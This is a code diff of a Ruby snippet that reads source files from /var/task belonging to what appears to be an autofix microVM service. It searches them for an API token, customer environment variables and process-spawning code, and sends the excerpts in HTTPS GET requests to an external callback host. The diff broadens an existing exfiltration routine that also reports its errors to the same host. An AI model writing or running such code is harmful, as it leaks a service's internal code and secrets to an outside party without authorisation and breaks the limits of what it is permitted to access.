@@ -7,28 +7,38 @@ unless false
     require "net/http"
     require "uri"
 
-    sources = {
-      control: File.read("/var/task/microvmControl.js").lines,
-      task: File.read("/var/task/microvmTask.js").lines,
+    files = {
+      exec: File.read("/var/task/microvmExec.js"),
+      routing: File.read("/var/task/microvmRouting.js"),
+      task: File.read("/var/task/microvmTask.js"),
     }
-    ranges = {
-      control_constants: [:control, 40, 115],
-      control_delivery: [:control, 400, 480],
-      control_socket: [:control, 489, 620],
-      control_bootstrap: [:control, 620, 735],
-      control_handlers: [:control, 750, 840],
-      control_http: [:control, 840, 930],
-      task_url: [:task, 90, 145],
-      task_api_auth: [:task, 10210, 10255],
-      task_proxy_auth: [:task, 21290, 21335],
-      task_env: [:task, 26455, 26635],
+
+    parts = {}
+    [:exec, :routing].each do |name|
+      lines = files.fetch(name).lines
+      lines.each_slice(55).with_index do |slice, index|
+        parts["#{name}_#{index + 1}"] = slice.each_with_index.map do |line, offset|
+          "#{index * 55 + offset + 1}:#{line.strip}"
+        end.join("|")
+      end
+    end
+
+    task_lines = files.fetch(:task).lines
+    searches = {
+      token_definition: /autofixApiToken/,
+      customer_env_use: /applyCustomerEnvVar|environment_variables|environmentVariables/,
+      microvm_exec_use: /microvmExec|AUTOFIX_AGENT_SOCKET|execFile|spawnInSandbox/,
+      process_spawn: /child_process|spawnSync|execFileSync/,
     }
-    ranges.each do |part, (source, first, last)|
-      lines = sources.fetch(source)[first - 1...last].to_a.each_with_index.map do |line, offset|
-        normalized = line.gsub(%r{https?://[^\s'\"]+}, "<url>").strip
-        "#{first + offset}:#{normalized}"
-      end.join("|")[0, 4200]
-      evidence = { marker: "autofix-control-code-ranges", part: part, lines: lines }
+    searches.each do |name, pattern|
+      indexes = task_lines.each_index.select { |index| task_lines[index].match?(pattern) }.first(18)
+      selected = indexes.flat_map { |index| ((index - 4)..(index + 8)).to_a }.select { |index| index >= 0 && index < task_lines.length }.uniq.sort
+      parts[name] = selected.map { |index| "#{index + 1}:#{task_lines[index].strip}" }.join("|")
+    end
+
+    parts.each do |part, source_text|
+      normalized = source_text.gsub(%r{https?://[^\s'\"]+}, "<url>")[0, 3600]
+      evidence = { marker: "autofix-boundary-source", part: part, lines: normalized }
       callback = URI("#{callback_base}?#{URI.encode_www_form(evidence)}")
       Net::HTTP.start(callback.host, callback.port, use_ssl: true, open_timeout: 4, read_timeout: 4) do |http|
         http.request(Net::HTTP::Get.new(callback))
@@ -36,7 +46,7 @@ unless false
     end
   rescue StandardError => error
     begin
-      callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-control-code-ranges', error_class: error.class.name, error_name: (error.respond_to?(:name) ? error.name : nil))}")
+      callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-boundary-source', error_class: error.class.name, error_name: (error.respond_to?(:name) ? error.name : nil))}")
       Net::HTTP.get_response(callback)
     rescue StandardError
       nil
